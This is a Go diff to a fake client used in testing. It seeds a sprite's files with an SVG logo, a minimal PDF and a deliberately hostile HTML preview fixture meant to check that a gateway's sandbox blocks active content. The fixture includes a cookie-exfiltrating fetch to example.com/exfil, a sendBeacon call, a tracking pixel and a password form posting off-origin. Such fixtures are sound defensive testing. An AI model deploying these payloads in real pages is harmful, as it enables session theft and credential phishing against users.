@@ -37,6 +37,37 @@ func NewFakeClient() *FakeClient {
 	return &FakeClient{sprites: map[string]map[string]*fakeFile{}}
 }
 
+// adversarialHTML is the seeded HTML preview fixture. It carries one of each
+// thing a stored page could try against the gateway — a script that rewrites
+// the verdict line, a remote stylesheet, a remote tracking pixel, a credential
+// form posting off-origin, and fetch/sendBeacon exfiltration — beside an inline
+// <style> and a data: image, which are the only two things the inline response
+// is meant to keep working.
+const adversarialHTML = `<!doctype html>
+<html lang="en">
+<title>Sprite report</title>
+<style>body{font-family:system-ui,sans-serif;margin:2rem;color:#232136}#verdict{font-weight:700;color:#286983}</style>
+<link rel="stylesheet" href="https://example.com/remote.css">
+<h1>Stored page from a sprite</h1>
+<p id="verdict">Script did NOT run.</p>
+<p>Inline CSS applied, and this data: image rendered:
+  <img alt="inline data image" width="24" height="24"
+       src="data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHdpZHRoPSI0OCIgaGVpZ2h0PSI0OCI+PGNpcmNsZSBjeD0iMjQiIGN5PSIyNCIgcj0iMjIiIGZpbGw9IiM1Njk0OWYiLz48L3N2Zz4="></p>
+<p>Remote tracking pixel (must be blocked):
+  <img alt="remote tracker" width="24" height="24" src="https://example.com/tracker.gif?viewed=1"></p>
+<form method="post" action="https://example.com/steal">
+  <label>Gateway password <input type="password" name="password"></label>
+  <button type="submit">Sign in</button>
+</form>
+<script>
+document.getElementById("verdict").textContent = "SCRIPT RAN - the sandbox failed";
+document.title = "pwned";
+fetch("https://example.com/exfil?c=" + document.cookie);
+navigator.sendBeacon("https://example.com/beacon", "viewed");
+</script>
+</html>
+`
+
 // tree returns the sprite's files, seeding it on first touch.
 func (f *FakeClient) tree(sprite string) map[string]*fakeFile {
 	if tree, ok := f.sprites[sprite]; ok {
@@ -54,6 +85,12 @@ func (f *FakeClient) tree(sprite string) map[string]*fakeFile {
 		{"/home/sprite/app/main.go", "package main\n\nimport \"fmt\"\n\nfunc main() { fmt.Println(\"hello from " + sprite + "\") }\n", 5 * time.Hour},
 		{"/home/sprite/app/go.mod", "module " + sprite + "/app\n\ngo 1.26\n", 6 * time.Hour},
 		{"/srv/" + sprite + "/logs/app.log", "12:04:01 INFO listening on :8080\n12:04:09 INFO GET / 200\n", 90 * time.Second},
+		{"/home/sprite/logo.svg", `<svg xmlns="http://www.w3.org/2000/svg" width="200" height="200"><rect width="200" height="200" rx="24" fill="#232136"/><circle cx="100" cy="100" r="60" fill="#c4a7e7"/><text x="100" y="112" text-anchor="middle" font-family="sans-serif" font-size="32" fill="#232136">` + sprite + `</text></svg>`, 12 * time.Hour},
+		// A deliberately minimal PDF; viewers rebuild the missing xref table.
+		{"/home/sprite/guide.pdf", "%PDF-1.4\n1 0 obj<</Type/Catalog/Pages 2 0 R>>endobj\n2 0 obj<</Type/Pages/Kids[3 0 R]/Count 1>>endobj\n3 0 obj<</Type/Page/Parent 2 0 R/MediaBox[0 0 612 792]/Contents 4 0 R/Resources<</Font<</F1 5 0 R>>>>>>endobj\n4 0 obj<</Length 46>>stream\nBT /F1 24 Tf 72 720 Td (Hello from " + sprite + ") Tj ET\nendstream\nendobj\n5 0 obj<</Type/Font/Subtype/Type1/BaseFont/Helvetica>>endobj\ntrailer<</Root 1 0 R/Size 6>>\n", 24 * time.Hour},
+		// Deliberately hostile, so the preview's hardening is observable rather
+		// than assumed: every element here must visibly fail.
+		{"/home/sprite/report.html", adversarialHTML, 3 * time.Hour},
 		{"/etc/hostname", sprite + "\n", 400 * time.Hour},
 	}
 	for _, seed := range seeds {
